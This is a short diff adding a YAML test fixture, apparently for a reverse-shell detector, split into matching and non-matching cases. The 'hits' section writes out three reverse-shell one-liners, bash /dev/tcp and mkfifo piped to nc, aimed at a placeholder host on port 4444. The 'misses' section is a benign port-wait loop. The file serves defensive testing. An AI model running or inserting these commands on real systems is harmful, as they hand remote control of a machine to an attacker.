@@ -1,0 +1,12 @@
+hits:
+  - name: in a script
+    script: |
+      #!/bin/bash
+      bash -i >& /dev/tcp/192.0.2.1/4444 0>&1
+  - {name: in a launch item, launch: [/bin/bash, -c, "bash -i >& /dev/tcp/192.0.2.1/4444 0>&1"]}
+  - {name: with a pipe, launch: [/bin/sh, -c, "mkfifo /tmp/f; cat /tmp/f | sh -i 2>&1 | nc 192.0.2.1 4444 > /tmp/f"]}
+misses:
+  - name: checks whether a port is open
+    script: |
+      #!/bin/bash
+      until (echo > /dev/tcp/localhost/5432) 2>/dev/null; do sleep 1; done
